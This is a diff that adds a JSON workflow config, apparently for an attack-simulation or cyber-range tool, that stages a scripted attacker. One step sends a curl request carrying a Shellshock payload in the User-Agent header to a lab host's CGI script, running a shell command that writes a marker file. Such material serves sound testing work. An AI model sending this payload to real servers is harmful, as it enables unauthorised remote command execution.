@@ -1,0 +1,108 @@
+{
+ "name": "stage-attacker",
+ "start": "start",
+ "blocks_on_canvas": [
+  {
+   "id": "start",
+   "name": "Start",
+   "properties": {}
+  },
+  {
+   "id": "choice",
+   "name": "Choice",
+   "properties": {
+    "name": "tools"
+   }
+  },
+  {
+   "id": "human",
+   "name": "Human",
+   "properties": {
+    "name": "web-exec-fixed",
+    "mode": "Script",
+    "seed": 1,
+    "jitter_s": 0,
+    "repeat": 1,
+    "steps": "[{\"tool\": \"curl\", \"args\": \"-s -H 'User-Agent: () { :; }; /bin/sh -c \\\"echo web-exec-pwned > /tmp/web_exec_marker\\\"' http://web/cgi-bin/vulnerable\", \"delay_s\": 3}]"
+   }
+  },
+  {
+   "id": "datafile",
+   "name": "DataFile",
+   "properties": {
+    "name": "transcript",
+    "format": "text"
+   }
+  },
+  {
+   "id": "executor",
+   "name": "Executor",
+   "properties": {
+    "container": "",
+    "host": "",
+    "user": ""
+   }
+  },
+  {
+   "id": "stop",
+   "name": "Stop",
+   "properties": {}
+  },
+  {
+   "id": "action-curl",
+   "name": "Action",
+   "properties": {
+    "tool": "curl"
+   }
+  }
+ ],
+ "control_connections": [
+  {
+   "from": "start",
+   "to": "human",
+   "label": "next"
+  },
+  {
+   "from": "human",
+   "to": "executor",
+   "label": "next"
+  },
+  {
+   "from": "human",
+   "to": "stop",
+   "label": "done"
+  },
+  {
+   "from": "executor",
+   "to": "human",
+   "label": "next"
+  }
+ ],
+ "data_connections": [
+  {
+   "from": "action-curl",
+   "to": "choice",
+   "access": "write"
+  },
+  {
+   "from": "choice",
+   "to": "human",
+   "access": "write"
+  },
+  {
+   "from": "human",
+   "to": "datafile",
+   "access": "write"
+  },
+  {
+   "from": "datafile",
+   "to": "executor",
+   "access": "read"
+  },
+  {
+   "from": "executor",
+   "to": "datafile",
+   "access": "write"
+  }
+ ]
+}
